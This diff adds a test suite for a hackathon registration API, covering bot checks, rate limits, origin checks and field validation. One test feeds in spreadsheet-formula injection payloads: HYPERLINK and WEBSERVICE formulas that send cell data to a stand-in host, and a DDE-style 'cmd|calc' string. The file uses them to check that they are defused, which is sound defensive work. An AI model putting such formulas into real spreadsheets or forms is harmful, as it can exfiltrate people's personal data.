@@ -1,0 +1,170 @@
+// Tests for the registration server step. Run with: npm test (Node 24).
+// Every attack from the security review is here, plus the normal path.
+import { test } from 'node:test';
+import assert from 'node:assert/strict';
+import { handle, type Deps } from '../api/register.ts';
+import { validate, safeCell, clean, COLUMNS } from '../src/lib/registration.ts';
+
+const OPEN = new Date('2026-12-22T10:00:00+05:30');
+const FLOW = 'https://flow.example/trigger?sig=secret';
+
+function person(i: number, extra: Record<string, unknown> = {}) {
+  return { name: `Test Person ${i}`, email: `p${i}@example.com`, phone: `98765432${10 + i}`, course: 'BTech CSE', year: '2nd year', diet: 'Veg', ...extra };
+}
+function good(over: Record<string, unknown> = {}) {
+  return {
+    turnstileToken: 'token-ok',
+    website: '',
+    team: { name: 'Night Owls', size: '3', category: 'Physical AI', fromUai: 'No', university: 'Example Institute', city: 'Pune', food: 'Yes' },
+    people: [person(1), person(2), person(3)],
+    heardFrom: 'Instagram',
+    consent: { shareDetails: true, adults: true },
+    ...over,
+  };
+}
+function deps(over: Partial<Deps> & { env?: Record<string, string> } = {}) {
+  const sent: unknown[] = [];
+  const d: Deps & { sent: unknown[] } = {
+    env: { REGISTER_FLOW_URL: FLOW, TURNSTILE_SECRET_KEY: 'ts-secret', VERCEL_ENV: 'production', ...(over.env ?? {}) },
+    now: () => OPEN,
+    hits: new Map(),
+    leaders: new Map(),
+    sent,
+    fetch: (async (url: string, init: RequestInit) => {
+      if (String(url).includes('turnstile')) {
+        const token = new URLSearchParams(String(init.body)).get('response');
+        return new Response(JSON.stringify({ success: token === 'token-ok' }));
+      }
+      sent.push(JSON.parse(String(init.body)));
+      return new Response('{"ok":true}', { status: 200 });
+    }) as typeof fetch,
+    ...over,
+  } as Deps & { sent: unknown[] };
+  return d;
+}
+function req(body: unknown, headers: Record<string, string> = {}) {
+  const raw = typeof body === 'string' ? body : JSON.stringify(body);
+  return new Request('https://hawkathon.example/api/register', {
+    method: 'POST',
+    headers: { 'content-type': 'application/json', host: 'hawkathon.example', origin: 'https://hawkathon.example', 'x-forwarded-for': '1.2.3.4', ...headers },
+    body: raw,
+  });
+}
+
+test('a normal team registers and the flow gets a clean 14-column row', async () => {
+  const d = deps();
+  const res = await handle(req(good()), d);
+  const out = await res.json();
+  assert.equal(res.status, 200);
+  assert.match(out.teamId, /^HK3-[2-9A-HJ-NP-Z]{6}$/);
+  assert.equal(d.sent.length, 1);
+  const row = d.sent[0] as Record<string, string>;
+  assert.deepEqual(Object.keys(row), [...COLUMNS]);
+  assert.equal(row.teamId, out.teamId);                 // ID made on the server
+  assert.equal(row.submittedAt, '22 Dec 2026, 10:00 am'); // time from the server clock
+  assert.equal(row.college, 'Example Institute, Pune');
+  assert.equal(row.food, 'Yes (Veg 3)');
+  assert.equal(row.members.split('\n').length, 3);
+});
+
+test('the flow link is never in the response', async () => {
+  const res = await handle(req(good()), deps());
+  assert.ok(!(await res.text()).includes('sig=secret'));
+});
+
+test('spreadsheet formulas are defused in every field', async () => {
+  const d = deps();
+  const evil = good({
+    team: { name: '=HYPERLINK("http://x/?"&J2,"Open")', size: '2', category: 'Physical AI', fromUai: 'No', university: '=WEBSERVICE("http://x/"&I2)', city: '+Pune', food: 'No' },
+    people: [person(1, { name: '@SUM(9*9) Ravi', course: '-2+3' }), person(2, { name: '＝cmd|calc' })],
+  });
+  const res = await handle(req(evil), d);
+  assert.equal(res.status, 200);
+  const row = d.sent[0] as Record<string, string>;
+  for (const k of COLUMNS) assert.ok(!/^[=+\-@＝＋－＠]/.test(row[k]), `${k} still starts with a formula character: ${row[k]}`);
+  assert.equal(row.teamName, `'=HYPERLINK("http://x/?"&J2,"Open")`);
+  assert.equal(row.college, `'=WEBSERVICE("http://x/"&I2), +Pune`);
+  assert.ok(row.members.includes('/calc'), 'the "|" inside a name is replaced so it cannot fake a new column');
+});
+
+test('outside the registration window is refused, whatever the device clock says', async () => {
+  const before = await handle(req(good()), deps({ now: () => new Date('2026-12-20T23:59:00+05:30') }));
+  const after = await handle(req(good()), deps({ now: () => new Date('2027-01-22T00:00:30+05:30') }));
+  assert.equal(before.status, 403);
+  assert.equal(after.status, 403);
+  const lastMinute = await handle(req(good()), deps({ now: () => new Date('2027-01-21T23:59:00+05:30') }));
+  assert.equal(lastMinute.status, 200);
+});
+
+test('bots without a valid human check are refused', async () => {
+  assert.equal((await handle(req(good({ turnstileToken: 'forged' })), deps())).status, 403);
+  assert.equal((await handle(req(good({ turnstileToken: undefined })), deps())).status, 403);
+});
+
+test('production refuses to run without the human check configured', async () => {
+  const res = await handle(req(good()), deps({ env: { TURNSTILE_SECRET_KEY: '' } as Record<string, string> }));
+  assert.equal(res.status, 503);
+});
+
+test('honeypot filled means refused', async () => {
+  assert.equal((await handle(req(good({ website: 'http://spam' })), deps())).status, 400);
+});
+
+test('spam burst from one network is cut off', async () => {
+  const d = deps();
+  const codes: number[] = [];
+  for (let i = 0; i < 8; i++) {
+    const b = good({ people: [person(10 * i + 1), person(10 * i + 2), person(10 * i + 3)] });
+    codes.push((await handle(req(b), d)).status);
+  }
+  assert.deepEqual(codes.slice(0, 5), [200, 200, 200, 200, 200]);
+  assert.ok(codes.slice(5).every((c) => c === 429));
+  assert.equal(d.sent.length, 5);
+});
+
+test('the same team leader cannot register again within minutes', async () => {
+  const d = deps();
+  assert.equal((await handle(req(good()), d)).status, 200);
+  assert.equal((await handle(req(good(), { 'x-forwarded-for': '5.6.7.8' }), d)).status, 409);
+});
+
+test('oversized, malformed and wrong-type requests are refused', async () => {
+  const big = good({ team: { ...good().team, name: 'A'.repeat(20000) } });
+  assert.equal((await handle(req(big), deps())).status, 413);
+  assert.equal((await handle(req('{not json'), deps())).status, 400);
+  assert.equal((await handle(req('[1,2,3]'), deps())).status, 400);
+  assert.equal((await handle(req(good(), { 'content-type': 'text/plain' }), deps())).status, 415);
+  assert.equal((await handle(new Request('https://hawkathon.example/api/register'), deps())).status, 405);
+});
+
+test('requests from another website are refused', async () => {
+  assert.equal((await handle(req(good(), { origin: 'https://evil.example' }), deps())).status, 403);
+});
+
+test('field rules: sizes, allowed values, formats, duplicates, consent', () => {
+  const bad = (over: Record<string, unknown>) => validate(good(over), OPEN);
+  const status = (r: ReturnType<typeof validate>) => ('status' in r ? r.status : 200);
+  assert.equal(status(bad({ team: { ...good().team, size: '99' } })), 400);
+  assert.equal(status(bad({ team: { ...good().team, size: '1' } })), 400);
+  assert.equal(status(bad({ team: { ...good().team, category: 'anything' } })), 400);
+  assert.equal(status(bad({ team: { ...good().team, name: 'x'.repeat(41) } })), 400);
+  assert.equal(status(bad({ people: [person(1), person(2)] })), 400); // 3 declared, 2 given
+  assert.equal(status(bad({ people: [person(1, { email: 'not-an-email' }), person(2), person(3)] })), 400);
+  assert.equal(status(bad({ people: [person(1, { phone: '123' }), person(2), person(3)] })), 400);
+  assert.equal(status(bad({ people: [person(1, { year: '9th year' }), person(2), person(3)] })), 400);
+  assert.equal(status(bad({ people: [person(1, { diet: 'Pizza' }), person(2), person(3)] })), 400);
+  assert.equal(status(bad({ people: [person(1), person(2, { email: 'P1@example.com' }), person(3)] })), 400);
+  assert.equal(status(bad({ people: [person(1), person(2, { phone: '+91' + person(1).phone }), person(3)] })), 400);
+  assert.equal(status(bad({ people: [person(1, { name: '12345' }), person(2), person(3)] })), 400);
+  assert.equal(status(bad({ heardFrom: '=1+1' })), 400);
+  assert.equal(status(bad({ consent: { shareDetails: true, adults: false } })), 400);
+  assert.equal(status(bad({ consent: { shareDetails: 'true', adults: true } })), 400);
+  assert.equal(status(bad({ team: { ...good().team, extra: 'ignored' }, unknownField: 'x' })), 200); // extras are ignored, never stored
+});
+
+test('clean() strips control and invisible characters and line breaks', () => {
+  assert.equal(clean('  Ravi\n​Kumar\t|x  '), 'Ravi Kumar /x');
+  assert.equal(clean(42), '');
+  assert.equal(safeCell('-5'), "'-5");
+  assert.equal(safeCell('Ravi'), 'Ravi');
+});
